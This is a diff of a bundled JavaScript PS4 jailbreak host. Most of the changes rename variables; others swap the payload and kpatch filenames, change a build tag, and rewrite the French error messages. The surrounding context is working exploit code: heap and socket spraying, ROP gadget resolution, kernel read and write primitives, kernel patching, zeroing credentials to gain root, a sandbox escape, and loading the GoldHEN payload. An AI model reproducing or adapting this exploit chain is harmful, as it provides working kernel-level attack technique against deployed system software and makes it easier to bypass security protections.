@@ -10198,7 +10198,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
         k_kl_lock: 945248,
         k_evf_cv: 7885352,
         kpatch: "1352.bin",
-        payload: "hen.bin",
+        payload: "kylian.bin",
         fw_status: "state=663-LIVE-on-hardware shares=13.50 (webkit+libkernel) kernel_rvas=MEASURED-from-kernel_1352.elf (kdump5 tier1 36MB pass=39/0, kderive 16/16 recipes) kpatch=1352.bin-24-sites-verified-OFFLINE-ONLY payload=payload2.bin bug=663"
       });
       PS4["13.02"] = Object.assign({}, PS4["13.00"], {
@@ -10284,7 +10284,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
         alias_of: "13.52-webkit",
         fw_status: "state=14.02-local-test webkit=13.52-identical kernel=afterglow payload=kylian.bin-Kylian-v2.4b18.14",
         payload: "kylian.bin",
-        kpatch: "1400.bin"
+        kpatch: "1402.bin"
       });
       PS4["14.04"] = {
         alias_of: null,
@@ -11182,7 +11182,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   }
   function _stage10Payload() {
     _stage10Payload = _asyncToGenerator(_regenerator().m(function _callee1(c, d) {
-      var uid, sandboxStub, sandbox, r, mprotectStub, trial, trialAddr, rv, err, blob, size, jfd, mapJit, entry, chunk, check, out, got, at, _at, n, i, _at2, _n3, _i63, _rv, uidAfter, deadline, waited, readStub, rxBase, threadEntry, expected, actual, signatureOk, handle, paths, auditPaths, foundBefore, launch, handleValue, started, _loop2, _i66, _arr;
+      var uid, sandboxStub, sandbox, r, mprotectStub, trial, trialAddr, rv, err, blob, size, jfd, mapJit, entry, chunk, check, out, got, at, _at, n, i, _at2, _n3, _i64, _rv, uidAfter, deadline, waited, readStub, rxBase, threadEntry, expected, actual, signatureOk, handle, paths, auditPaths, foundBefore, launch, handleValue, started, _loop2, _i67, _arr;
       return _regenerator().w(function (_context10) {
         while (1) switch (_context10.n) {
           case 0:
@@ -11251,7 +11251,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             for (_at2 = blob.length; _at2 < size; _at2 += 8192) {
               _n3 = Math.min(8192, size - _at2);
               d.copyOut(entry + BigInt(_at2), check, _n3);
-              for (_i63 = 0; _i63 < _n3; _i63++) if (got[_i63] !== 0) fin("L HEN BSS nonzero at " + (_at2 + _i63));
+              for (_i64 = 0; _i64 < _n3; _i64++) if (got[_i64] !== 0) fin("L HEN BSS nonzero at " + (_at2 + _i64));
             }
             log("L-HEN-BSS", "zero_from=" + blob.length + " span=" + size);
             if (!(c.params.get("goldhen") === "1")) {
@@ -11314,11 +11314,11 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             auditPaths = function auditPaths(phase) {
               var found = 0;
               log("L-HEN-AUDIT-START", "phase=" + phase + " getuid=" + scn("getuid"));
-              for (var _i64 = 0, _paths = paths; _i64 < _paths.length; _i64++) {
-                var path = _paths[_i64];
+              for (var _i65 = 0, _paths = paths; _i65 < _paths.length; _i65++) {
+                var path = _paths[_i65];
                 var pathBuf = allocBuf(path.length + 1);
                 var bytes = new Uint8Array(pathBuf.ab);
-                for (var _i65 = 0; _i65 < path.length; _i65++) bytes[_i65] = path.charCodeAt(_i65);
+                for (var _i66 = 0; _i66 < path.length; _i66++) bytes[_i66] = path.charCodeAt(_i66);
                 bytes[path.length] = 0;
                 var fd = scn("open", pathBuf.addr, 0, 0);
                 var _err = fd < 0 ? c.errno() : 0;
@@ -11346,7 +11346,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               return _regenerator().w(function (_context1) {
                 while (1) switch (_context1.n) {
                   case 0:
-                    delay = _arr[_i66];
+                    delay = _arr[_i67];
                     _context1.n = 1;
                     return new Promise(function (resolve) {
                       return setTimeout(resolve, delay);
@@ -11360,15 +11360,15 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 }
               }, _loop2);
             });
-            _i66 = 0, _arr = [3e3, 7e3];
+            _i67 = 0, _arr = [3e3, 7e3];
           case 8:
-            if (!(_i66 < _arr.length)) {
+            if (!(_i67 < _arr.length)) {
               _context10.n = 10;
               break;
             }
             return _context10.d(_regeneratorValues(_loop2()), 9);
           case 9:
-            _i66++;
+            _i67++;
             _context10.n = 8;
             break;
           case 10:
@@ -11471,7 +11471,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   }
   function _runPs4Debug() {
     _runPs4Debug = _asyncToGenerator(_regenerator().m(function _callee11(c, d) {
-      var blob, diagnostics, _loop3, _i67, _diagnostics, size, jfd, m, entry, chunk, check, out, got, at, _at3, n, i, rv;
+      var blob, diagnostics, _loop3, _i68, _diagnostics, size, jfd, m, entry, chunk, check, out, got, at, _at3, n, i, rv;
       return _regenerator().w(function (_context13) {
         while (1) switch (_context13.n) {
           case 0:
@@ -11491,7 +11491,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               return _regenerator().w(function (_context12) {
                 while (1) switch (_context12.n) {
                   case 0:
-                    _diagnostics$_i = _slicedToArray(_diagnostics[_i67], 3), offset = _diagnostics$_i[0], expectedHex = _diagnostics$_i[1], stage = _diagnostics$_i[2];
+                    _diagnostics$_i = _slicedToArray(_diagnostics[_i68], 3), offset = _diagnostics$_i[0], expectedHex = _diagnostics$_i[1], stage = _diagnostics$_i[2];
                     expectedBytes = expectedHex.match(/../g).map(function (x) {
                       return parseInt(x, 16);
                     });
@@ -11508,15 +11508,15 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
                 }
               }, _loop3);
             });
-            _i67 = 0, _diagnostics = diagnostics;
+            _i68 = 0, _diagnostics = diagnostics;
           case 2:
-            if (!(_i67 < _diagnostics.length)) {
+            if (!(_i68 < _diagnostics.length)) {
               _context13.n = 4;
               break;
             }
             return _context13.d(_regeneratorValues(_loop3()), 3);
           case 3:
-            _i67++;
+            _i68++;
             _context13.n = 2;
             break;
           case 4:
@@ -11568,7 +11568,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   }
   function _runKevent2() {
     _runKevent2 = _asyncToGenerator(_regenerator().m(function _callee12(c) {
-      var kob, magic, scratch16a, scratch16b, buf32k, buf200, rth, cl, stage3, anchorFd, victimCount, victims, i, _phaseSpray, fds, mr, page, leakKq, res, dAnchor, dVictims, _i68, fd, d, e, f, applyPatch, guardScan, credential, g2;
+      var kob, magic, scratch16a, scratch16b, buf32k, buf200, rth, cl, stage3, anchorFd, victimCount, victims, i, _phaseSpray, fds, mr, page, leakKq, res, dAnchor, dVictims, _i69, fd, d, e, f, applyPatch, guardScan, credential, g2;
       return _regenerator().w(function (_context14) {
         while (1) switch (_context14.n) {
           case 0:
@@ -11617,9 +11617,9 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             dAnchor = scn("socket", AF_INET, SOCK_DGRAM, 0);
             if (dAnchor < 3) fin("D anchor socket rc=" + dAnchor);
             dVictims = [];
-            for (_i68 = 0; _i68 < 160; _i68++) {
+            for (_i69 = 0; _i69 < 160; _i69++) {
               fd = scn("socket", AF_INET, SOCK_DGRAM, 0);
-              if (fd < 3) fin("D victim socket index=" + _i68 + " rc=" + fd);
+              if (fd < 3) fin("D victim socket index=" + _i69 + " rc=" + fd);
               dVictims.push(fd);
             }
             log("D-SOCKETS", "anchor=" + dAnchor + " victims=" + dVictims.length + " first=" + dVictims[0] + " last=" + dVictims[dVictims.length - 1]);
@@ -12403,7 +12403,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   }
   function _fetchBytes() {
     _fetchBytes = _asyncToGenerator(_regenerator().m(function _callee13(url, tag) {
-      var warm, bust, r, _t27, _t28, _t29, _t30;
+      var warm, bust, r, _t29, _t30, _t31, _t32;
       return _regenerator().w(function (_context15) {
         while (1) switch (_context15.p = _context15.n) {
           case 0:
@@ -12420,7 +12420,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             break;
           case 2:
             _context15.p = 2;
-            _t27 = _context15.v;
+            _t29 = _context15.v;
           case 3:
             _context15.p = 3;
             bust = url + (url.indexOf("?") === -1 ? "?" : "&") + "_=" + BUILD;
@@ -12437,16 +12437,16 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             say("[" + tag + "] " + url + " HTTP " + r.status);
             return _context15.a(2, null);
           case 5:
-            _t28 = Uint8Array;
+            _t30 = Uint8Array;
             _context15.n = 6;
             return r.arrayBuffer();
           case 6:
-            _t29 = _context15.v;
-            return _context15.a(2, new _t28(_t29));
+            _t31 = _context15.v;
+            return _context15.a(2, new _t30(_t31));
           case 7:
             _context15.p = 7;
-            _t30 = _context15.v;
-            say("[" + tag + "] " + url + " unreachable: " + (_t30 && _t30.message));
+            _t32 = _context15.v;
+            say("[" + tag + "] " + url + " unreachable: " + (_t32 && _t32.message));
             return _context15.a(2, null);
         }
       }, _callee13, null, [[3, 7], [0, 2]]);
@@ -12458,7 +12458,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   }
   function _runPatchSet() {
     _runPatchSet = _asyncToGenerator(_regenerator().m(function _callee14(room) {
-      var c, pset, fwN, candidates, i, r2, buf, pr, _t31, _t32, _t33, _t34;
+      var c, pset, fwN, candidates, i, r2, buf, pr, _t33, _t34, _t35, _t36;
       return _regenerator().w(function (_context16) {
         while (1) switch (_context16.p = _context16.n) {
           case 0:
@@ -12484,12 +12484,12 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               _context16.n = 6;
               break;
             }
-            _t31 = Uint8Array;
+            _t33 = Uint8Array;
             _context16.n = 5;
             return r2.arrayBuffer();
           case 5:
-            _t32 = _context16.v;
-            buf = new _t31(_t32);
+            _t34 = _context16.v;
+            buf = new _t33(_t34);
             if (buf.length) {
               pset = buf;
               say("[g] patch set " + candidates[i] + ", " + buf.length + " bytes");
@@ -12499,7 +12499,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             break;
           case 7:
             _context16.p = 7;
-            _t33 = _context16.v;
+            _t35 = _context16.v;
           case 8:
             i++;
             _context16.n = 2;
@@ -12509,7 +12509,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             break;
           case 10:
             _context16.p = 10;
-            _t34 = _context16.v;
+            _t36 = _context16.v;
           case 11:
             if (!(!pset || !pset.length)) {
               _context16.n = 12;
@@ -13277,7 +13277,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   }
   function _attempt() {
     _attempt = _asyncToGenerator(_regenerator().m(function _callee17(ctx2, opts) {
-      var missing, pin, m0, payload_path, blob, lib, libc, gad, name, want2, at, shot, hostPage, hostFree, kbase, win, r, _at4, found, _off, a, b, c2, d, voted, mark, tally, _off2, _a, _b3, best, top, second, _b4, n, kat, pf, probe, node, i, _off3, reach, _i69, a0, b0, above, below, note, ftab, maps, merged, walkLoop, r2, file, ops, sane, k2, r2b, hit, walked, _k34, from, upto, _above, _below, rights, locked, here, now, ceiling, widened, wRights, wTable, r3, boot, m1, before, m2, after, k, thread, gated, wOld, base2, failOut, done, failed2, _i70, bytes, got, proc, fdt, ofs, ucred, z4, offs, _i71, prison0, caps, rootvnode, iface, want, mode, _blob, _t35, _t36, _t37, _t38;
+      var missing, pin, m0, payload_path, blob, lib, libc, gad, name, want2, at, shot, hostPage, hostFree, kbase, win, r, _at4, found, _off, a, b, c2, d, voted, mark, tally, _off2, _a, _b3, best, top, second, _b4, n, kat, pf, probe, node, i, _off3, reach, _i70, a0, b0, above, below, note, ftab, maps, merged, walkLoop, r2, file, ops, sane, k2, r2b, hit, walked, _k34, from, upto, _above, _below, rights, locked, here, now, ceiling, widened, wRights, wTable, r3, boot, m1, before, m2, after, k, thread, gated, wOld, base2, failOut, done, failed2, _i71, bytes, got, proc, fdt, ofs, ucred, z4, offs, _i72, prison0, caps, rootvnode, iface, want, mode, _blob, _t37, _t38, _t39, _t40;
       return _regenerator().w(function (_context19) {
         while (1) switch (_context19.n) {
           case 0:
@@ -13338,13 +13338,13 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             return _context19.a(2, false);
           case 6:
             gad = {};
-            _t35 = _regeneratorKeys(GADGETS);
+            _t37 = _regeneratorKeys(GADGETS);
           case 7:
-            if ((_t36 = _t35()).done) {
+            if ((_t38 = _t37()).done) {
               _context19.n = 9;
               break;
             }
-            name = _t36.value;
+            name = _t38.value;
             want2 = unhex(GADGETS[name][1]);
             at = plus(libc, GADGETS[name][0]);
             if (sameBytes3(rdbuf(at, want2.length), want2)) {
@@ -13509,23 +13509,23 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               _context19.n = 25;
               break;
             }
-            _i69 = 0;
+            _i70 = 0;
           case 23:
-            if (!(_i69 < MAPS.length)) {
+            if (!(_i70 < MAPS.length)) {
               _context19.n = 25;
               break;
             }
-            a0 = MAPS[_i69][0], b0 = MAPS[_i69][1];
+            a0 = MAPS[_i70][0], b0 = MAPS[_i70][1];
             above = a0.hi < hostPage.hi || a0.hi === hostPage.hi && a0.low <= hostPage.low;
             below = hostPage.hi < b0.hi || hostPage.hi === b0.hi && hostPage.low < b0.low;
             if (!(above && below)) {
               _context19.n = 24;
               break;
             }
-            reach = Math.min(TUNE.entries, _i69 + 2);
+            reach = Math.min(TUNE.entries, _i70 + 2);
             return _context19.a(3, 25);
           case 24:
-            _i69++;
+            _i70++;
             _context19.n = 23;
             break;
           case 25:
@@ -13768,10 +13768,10 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             return _context19.a(2, failOut("[8] the patch pass did not return"));
           case 43:
             done = 0, failed2 = null;
-            for (_i70 = 0; _i70 < PATCHES.length; _i70++) {
-              bytes = unhex(PATCHES[_i70][1]);
-              got = k.read(kat(PATCHES[_i70][0]), bytes.length);
-              if (got && sameBytes3(got, bytes)) done++;else failed2 = failed2 || PATCHES[_i70][2];
+            for (_i71 = 0; _i71 < PATCHES.length; _i71++) {
+              bytes = unhex(PATCHES[_i71][1]);
+              got = k.read(kat(PATCHES[_i71][0]), bytes.length);
+              if (got && sameBytes3(got, bytes)) done++;else failed2 = failed2 || PATCHES[_i71][2];
             }
             say("[8] " + done + " of " + PATCHES.length + " kernel patches in place" + (failed2 ? " -- first missing: " + failed2 : ""));
             if (!(done < PATCHES.length)) {
@@ -13798,7 +13798,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
           case 46:
             z4 = new Uint8Array([0, 0, 0, 0]);
             offs = [4, 8, 12, 20];
-            for (_i71 = 0; _i71 < offs.length; _i71++) k.write(plus(ucred, offs[_i71]), z4);
+            for (_i72 = 0; _i72 < offs.length; _i72++) k.write(plus(ucred, offs[_i72]), z4);
             k.write(plus(ucred, 16), new Uint8Array([1, 0, 0, 0]));
             prison0 = k.read_v(kat(K2.prison0));
             if (!(!prison0 || !inText(prison0))) {
@@ -13889,11 +13889,11 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               _context19.n = 52;
               break;
             }
-            _t37 = iface;
+            _t39 = iface;
             _context19.n = 51;
             return loadGoldhen(want, k, kbase, hostFree, _blob);
           case 51:
-            _t37.payload = _context19.v;
+            _t39.payload = _context19.v;
             _context19.n = 56;
             break;
           case 52:
@@ -13904,11 +13904,11 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               _context19.n = 55;
               break;
             }
-            _t38 = iface;
+            _t40 = iface;
             _context19.n = 54;
             return loadPayload(want, _blob);
           case 54:
-            _t38.payload = _context19.v;
+            _t40.payload = _context19.v;
             try {
               if (typeof window.__fbNotify === "function") {
                 window.__fbNotify(iface.payload ? "GoldHEN upload\xE9" : "GoldHEN non d\xE9marr\xE9", iface.payload ? "GoldHEN v2.4b18.14 \xB7 FW " + FW_KEY + " \u2014 actif" : "le payload n'a pas pu \xEAtre lanc\xE9", iface.payload ? "ok" : "bad", 9e3);
@@ -14003,7 +14003,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   var init_afterglow = __esm({
     "src/afterglow.js": function src_afterglowJs() {
       init_int64();
-      BUILD = "sis3";
+      BUILD = "sis4";
       S = {
         open: 5,
         close: 6,
@@ -14558,7 +14558,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
   }
   function _runFb2() {
     _runFb2 = _asyncToGenerator(_regenerator().m(function _callee20(ctx2) {
-      var _kbase2, _t39;
+      var _kbase2, _t41;
       return _regenerator().w(function (_context22) {
         while (1) switch (_context22.p = _context22.n) {
           case 0:
@@ -14586,8 +14586,8 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             return _context22.a(2, false);
           case 4:
             _context22.p = 4;
-            _t39 = _context22.v;
-            log2("FB1400-PORT-FAIL", _t39 && _t39.message ? _t39.message : String(_t39));
+            _t41 = _context22.v;
+            log2("FB1400-PORT-FAIL", _t41 && _t41.message ? _t41.message : String(_t41));
             try {
               restorePin();
             } catch (restoreError) {
@@ -14778,7 +14778,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
         } catch (e) {}
       }
       function finishUI(ok, reason) {
-        if (SHOW_LOG || !document.body) return;
+        if (!document.body) return;
         if (ok) {
           notify("GoldHEN charg\xE9", "Noyau ouvert, payload en cours d'ex\xE9cution.", "ok", 8e3);
           try {
@@ -14812,7 +14812,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
             }
             var fr = document.getElementById("failMsg");
             if (fr) {
-              fr.textContent = "Aucune ecriture n'a ete faite. Firmwares supportes : 13.52, 14.00, 14.02.";
+              fr.textContent = String(__fbLastFw) === "14.04" ? "FW 14.04 : aucun exploit public n'existe, ni userland ni noyau. Slopkit et Afterglow ont ete corriges par Sony dans cette revision. Aucune ecriture n'a ete faite sur la console. Il n'y a rien a corriger dans ce host : attends un exploit public, ou utilise une console en 13.52 / 14.00 / 14.02." : "Aucune ecriture n'a ete faite. Firmwares supportes : 13.52, 14.00, 14.02.";
               fr.style.display = "block";
             }
             var br = document.getElementById("run");
@@ -14820,33 +14820,43 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
               br.disabled = false;
             }
             if (typeof window.__fbShowRetry === "function") window.__fbShowRetry();
+            var sr = document.getElementById("status");
+            if (sr) {
+              sr.textContent = "Non pris en charge";
+              sr.style.display = "";
+            }
           } catch (eR) {}
         } else {
+          document.body.className = "fail";
+          try {
+            var mf = document.getElementById("msg");
+            if (mf) {
+              mf.textContent = "ECHEC";
+              mf.className = "bad";
+            }
+            var stf = document.getElementById("status");
+            if (stf) {
+              stf.textContent = "Echec";
+              stf.style.display = "";
+            }
+          } catch (eM) {}
           try {
             var f0 = document.getElementById("failMsg");
-            if (f0) f0.textContent = "Jailbreak failed - refresh the page and try again";
+            if (f0) {
+              f0.textContent = "La chaine s'est arretee avant le noyau. Eteins completement la console (pas de veille), rallume-la, puis relance ce lien. Si l'echec se repete, ouvre diag.html sur la console et envoie le rapport.";
+              f0.style.display = "block";
+            }
           } catch (eF) {}
-          notify("Jailbreak \xE9chou\xE9", "Nouvelle tentative automatique en cours\u2026", "bad", 7e3);
+          notify("Echec", "La chaine n'a pas atteint le noyau. Redemarre la console puis relance.", "bad", 12e3);
           try {
             if (typeof window.__fbResetProgress === "function") window.__fbResetProgress();
           } catch (e) {}
-          document.body.className = "";
           try {
             var b = document.getElementById("run");
             if (b) b.disabled = false;
           } catch (e) {}
           try {
             if (typeof window.__fbShowRetry === "function") window.__fbShowRetry();
-          } catch (e) {}
-          try {
-            var st = document.getElementById("status");
-            if (st) {
-              st.textContent = "";
-              st.style.display = "none";
-            }
-          } catch (e) {}
-          try {
-            if (typeof window.__fbOnSoftFail === "function") window.__fbOnSoftFail();
           } catch (e) {}
         }
       }
@@ -14953,6 +14963,16 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
       function trace(tag, detail) {
         if (VERBOSE) mark(tag, detail);else post(tag, detail);
       }
+      var __fbLastFw = "";
+      function setStatusText(t) {
+        try {
+          var s = document.getElementById("status");
+          if (s) {
+            s.textContent = t;
+            s.style.display = "";
+          }
+        } catch (e) {}
+      }
       function state(t, c) {
         if (stateEl) {
           stateEl.textContent = t;
@@ -15039,7 +15059,7 @@ function _typeof(o) { "@babel/helpers - typeof"; return _typeof = "function" == 
       var kpatched = false;
       var payloadRunning = false;
       _asyncToGenerator(_regenerator().m(function _callee0() {
-        var p, opened, closeFd, bufAddr, put, makeCtx, layout, callAddr, errno, dynsymLookup, bigRed, makeRpc, ptrish, setNode0, presetNode0Dec, armOnce, wnode, neutralise, fireOk, whoHasF, reapNow, runChain, simPattern, decodeByte, oracleAt, sweepAt, planSub, emitSub, multiFire, kernFile, planLow, _offsetsFor, key, off, off14, info, fwKey, NO_PUBLIC_EXPLOIT, SUPPORTED_FW, isPs4, why, PRIMITIVE_ONLY, PRIMITIVE_LOUD2, carrier3, pp, cell2, nativeFn2, webkitBase2, aligned2, primitiveOk, errorFn2, libkernelBase2, DO_JB, DO_PATCH, DO_PAYLOAD, SKIPJB, KEEP_JB, FB1400_MODE, AFTERGLOW_MODE, NEED_K, missing, KPATCH_FILE, PAYLOAD_FILE, __fbAgImport, __fbPayloadWarm, needPatch, needPl, retryArg, RETRY_MAX, RETRY_KEY, retryCount, clearRetry, retryBenign, PRIMITIVE_LOUD, entryEvents, entryCount, carrier2, cell, nativeFn, webkitBase, errorFn, libkernelBase, libkernelAdjust, aligned, G, GAD, gated, _i43, _GAD, _GAD$_i, nm, rva, pat, a, good, i, argGadget, stubAddr, seeded, numStr, num3, o, v2, need, scanned, _o, _v, _num, miss, rd42, B2, symHash, cstrAt, phoff, phentsize, phnum, dynV, k, ph, strV, symV, hashV, symEnt, _k12, tag, val, mountStub, mountNum, nbucket, h, idx, guard, sym, sv, strBuf, typeAb, dirAb, specAb, argsAb, mrv, merr, PB_SIZE, M, pivotObj, pivotCell, sc2, restartAdvised, adviseRestart, _adviseRestart, relaunchPayload, _relaunchPayload, mini, ok, agOk, agRan, ag, agCtx, probed, hx, kn, kvb, kvOk, hxOk, pid, SETUID, _o2, _v2, suRv, uidNow, scratchAb, scratch, argAb, argAddr, argDv, lenAb, lenAddr, lenDv, IPPROTO_IPV62, IPV6_RTHDR2, AF_INET62, SOCK_DGRAM2, AF_UNIX, SOCK_STREAM2, numArg, NUM2, RTH_N, RTH_SIZE, RTH_LEN2, RTH_SEGLEFT, SCRATCH_PAGE, NODE0_DEC, SYS_MMAP, PROT_RW, MAP_PRIVATE, MAP_FIXED, MAP_ANON, NODE_SZ, N_LEAK, SPRAY, SPIN, CUT, CUT_MARGIN, bringWorker, _bringWorker, w1, w2, w1pid, w2pid, zoneOf, geomOk, mr, mgot, vs, tAb, tDv, RT, g1, s2, mAb, mU32, mU8, M_AD, OWNER_LO, OWNER_HI, lkAb, lkDv, lkAd, LX, LC, NBLOCK, bspAb, bspDv, bsp0, bsp1, brbAb, brqAb, brqDv, _k13, b, bidAb, CPU_LEVEL_WHICH, CPU_WHICH_TID, CPUSET_SZ, ID64, mskAb, mskDv, mskAd, affGot, savedMask, cores, _i47, coreArg, candidates, PINCORE, affSet, backMask, _iterator12, _step12, _c, otherCores, msk2Ab, msk2Dv, msk2Ad, aw, pinWorker, _pinWorker, OTHER, wpin, _i48, c, p1, p2, spAb, spDv, sp0, sp1, rbAb, rqAb, rqDv, _k14, _b, idAb2, idAd2, stAb2, stDv2, stAd2, toAb, toDv, toAd, TOWAIT, POOL, _i49, fd, pAb, pDv, pAd, N0DEC, SOL_SOCKET, SO_TYPE, n0dAb, n0dDv, n0dAd, armCount, waitMs, armTrace, REAP, REAPLEAK, PARK, LEAKRETRY, TRACEARM1, FAKEMISS, reapedGen, reapAt, lkNodes, lkNdv, lkNad, lkF64, NEXT_F64, STRIDE_F64, leakCurthread, _leakCurthread, CT1, rlc, rlp, rld, parkFail, prev, STEP_OFF, STEP_MAG, PAIR, TD_UCRED_OFF, CR_RUID_OFF, KA, KB, dumAb, dumDv, dumAd, DUM, snkAb, snkDv, snkAd, SNK, N0SINK, MAXN, nodeAb, nodeDv, nodeAd, lastFire, gfAb, gfDv, gfAd, glAb, glDv, glAd, firesArg, FIRES, fireIdx, X1, _i50, j, subA, dA, nA, pa, _j4, d, _j5, mA, kA, RED, dga, nDga, X2, W0, _i51, posA3, _j6, _d, _j7, _j8, totB, subB, dB, nB, pb, _j9, _d2, _j0, mB, R, UCRED, IDT, GATE_SZ, RVA_RSVD, STEPMAG, SWEEP, B, JOBS, NJ, NEED, lo, hi, q, _o3, anAb, anDv, anAd, _i52, _idx, _q, _o4, stepAd, probeAd, _k15, bad, _q2, J, obs, ones, edge, _k16, f, low, _d3, handlerLo, kbLo, KBASE, kbAligned, OID, O_NUM, O_VIS, O_RAN, KERN_FILE_NUM, ONUM_N, CAPS_B, CAPS_PR, CAPS_TARGET, CAPS_RESTORE, mf1, cb, on, bLo, bHi, setLo, setHi, capsWrote, capsSkip, capsPend, dN, fin2, allSet, IPV6_TCLASS, KF_MARK, kfSock, _tAb, _tDv, mibAb, mibDv, mibAd, KF_BYTES, kfAb, kfDv, kfAd, olAb, olDv, olAd, base0, curNum, pNum, _i53, _q3, after, got, capsLive, A_OID, A2_OID, B_OID, A_ARG1_CUR, A2_ARG1_CUR, B_ARG1, posA, posA2, planOk, _i54, _k17, _k18, kMib, kSysRead, kSysWrite, steer, kread32, kwrite32, read82, write82, kmAb, kmDv, kmAd, koAb, koDv, koAd, knAb, knDv, knAd, klAb, klDv, klAd, t1, t2, t2ok, _uidNow, t3, SCR4, o4, r4, b4, SCR8, o8, MAGIC8, r8, b8, t5ok, krwOk, kview, findStub, sameI64, kptr, NEG1, stSetuid, stGeteuid, stOpen, jbDone, kpDone, plDone, jbUcred, jbSaved, jbRestored, kpatchBlob, payloadBlob, SITES, r, i2, _r, P_UCRED, P_FD, TD_PROC, CR_UID, CR_RUID, CR_SVUID, CR_NGROUPS, CR_RGID, CR_PRISON, CR_SCECAPS1, CR_SCECAPS0, FD_RDIR, FD_JDIR, curproc, pFd, prison0, rootvn, srcOk, uidBefore, probePaths, before, _iterator13, _step13, pth, pab, pu8, _i55, _fd9, U, F, probeUid, uidNow2, euNow, suNow, rbUid, rbPrison, rbRdir, after2, escaped, _i56, _pth, _pab, _pu, _j1, _fd0, jitStub, kexecStub, jitFd, jitErr, KEXEC_MAP, mm, mapAddr, mapErr, mapOk, _o6, _lo, _hi, _k19, _k20, copied, _o7, sysent, gadget, SV, oNarg, oCall, oThr, gb, gadgetOk, sitesOk, _iterator14, _step14, _st, _b2, rc, armed, allEb, _iterator15, _step15, st, restored, sz, m, entry, mErr, entryOk, _o8, _lo2, _hi2, _k21, _k22, bad2, _o9, slot, fn, expect, thr, thrAddr, _rc, tdv, handle, TDU, _before, wasOk, _after, capsBack, mf3, ran2, xfData, xfFile, kfSeen, n, _i57, _o0, nodes, renew, _i58, _POOL, _fd1, drWbAb, drStAb, drStDv, drStAd, drBidAd, drGate, drGateSt, drGatePoll, _k23, _st2, drWr, drSpins, drDone, _k24, drSt, _k25, drDel, _n2, _iterator16, _step16, _fd10, _t13, _t14, _t15, _t16, _t17, _t18, _t19, _t20, _t21, _t22, _t23, _t24, _t25, _t26;
+        var p, opened, closeFd, bufAddr, put, makeCtx, layout, callAddr, errno, dynsymLookup, bigRed, makeRpc, ptrish, setNode0, presetNode0Dec, armOnce, wnode, neutralise, fireOk, whoHasF, reapNow, runChain, simPattern, decodeByte, oracleAt, sweepAt, planSub, emitSub, multiFire, kernFile, planLow, _offsetsFor, key, off, off14, info, fwKey, NO_PUBLIC_EXPLOIT, SUPPORTED_FW, isPs4, why, PRIMITIVE_ONLY, PRIMITIVE_LOUD2, carrier3, pp, cell2, nativeFn2, webkitBase2, aligned2, primitiveOk, errorFn2, libkernelBase2, DO_JB, DO_PATCH, DO_PAYLOAD, SKIPJB, KEEP_JB, FB1400_MODE, AFTERGLOW_MODE, NEED_K, missing, KPATCH_FILE, PAYLOAD_FILE, __fbAgImport, __fbPayloadWarm, needPatch, needPl, retryArg, RETRY_MAX, RETRY_KEY, retryCount, clearRetry, retryBenign, PRIMITIVE_LOUD, entryEvents, entryCount, carrier2, cell, nativeFn, webkitBase, errorFn, libkernelBase, libkernelAdjust, aligned, G, GAD, gated, _i43, _GAD, _GAD$_i, nm, rva, pat, a, good, i, argGadget, stubAddr, seeded, numStr, num3, o, v2, need, scanned, _o, _v, _num, miss, rd42, B2, symHash, cstrAt, phoff, phentsize, phnum, dynV, k, ph, strV, symV, hashV, symEnt, _k12, tag, val, mountStub, mountNum, nbucket, h, idx, guard, sym, sv, strBuf, typeAb, dirAb, specAb, argsAb, mrv, merr, PB_SIZE, M, pivotObj, pivotCell, sc2, restartAdvised, adviseRestart, _adviseRestart, relaunchPayload, _relaunchPayload, mini, ok, need2, missing2, _i47, f, okFile, r, msg2, agOk, agRan, ag, agCtx, probed, hx, kn, kvb, kvOk, hxOk, pid, SETUID, _o2, _v2, suRv, uidNow, scratchAb, scratch, argAb, argAddr, argDv, lenAb, lenAddr, lenDv, IPPROTO_IPV62, IPV6_RTHDR2, AF_INET62, SOCK_DGRAM2, AF_UNIX, SOCK_STREAM2, numArg, NUM2, RTH_N, RTH_SIZE, RTH_LEN2, RTH_SEGLEFT, SCRATCH_PAGE, NODE0_DEC, SYS_MMAP, PROT_RW, MAP_PRIVATE, MAP_FIXED, MAP_ANON, NODE_SZ, N_LEAK, SPRAY, SPIN, CUT, CUT_MARGIN, bringWorker, 